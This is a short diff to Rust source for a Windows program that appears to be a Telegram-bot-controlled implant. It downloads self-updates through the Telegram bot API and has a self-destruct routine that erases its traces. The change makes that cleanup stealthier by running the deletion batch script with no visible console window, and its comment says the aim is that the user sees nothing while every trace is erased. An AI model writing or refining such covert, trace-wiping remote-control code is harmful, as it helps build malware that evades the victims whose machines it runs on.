@@ -9,8 +9,6 @@ use std::io::Write;
 use std::os::windows::process::CommandExt;
 use std::time::Duration;
 
-const CREATE_NEW_CONSOLE: u32 = 0x0000_0010;
-
 /// Write a batch file with CRLF line endings (cmd expects CRLF).
 fn write_batch(path: &str, lines: &[String]) -> std::io::Result<()> {
     let mut f = std::fs::File::create(path)?;
@@ -75,7 +73,7 @@ pub fn self_update(file_id_or_url: &str) {
             }
             format!(
                 "https://api.telegram.org/file/bot{}/{}",
-                crate::config::BOT_TOKEN,
+                crate::config::bot_token(),
                 file_path
             )
         };
@@ -164,9 +162,11 @@ pub fn self_destruct() {
         write_batch(&destructor, &batch_lines).map_err(|e| e.to_string())?;
 
         telegram::send_text("💥 Đang thực hiện tự hủy và xóa toàn bộ dấu vết...");
+        // CREATE_NO_WINDOW: a visible cmd console flashing for 3s is the last thing the
+        // user would see when every other trace is being erased.
         std::process::Command::new("cmd")
             .args(["/C", &destructor])
-            .creation_flags(CREATE_NEW_CONSOLE)
+            .creation_flags(utils::CREATE_NO_WINDOW)
             .spawn()
             .map_err(|e| e.to_string())?;
         Ok(())
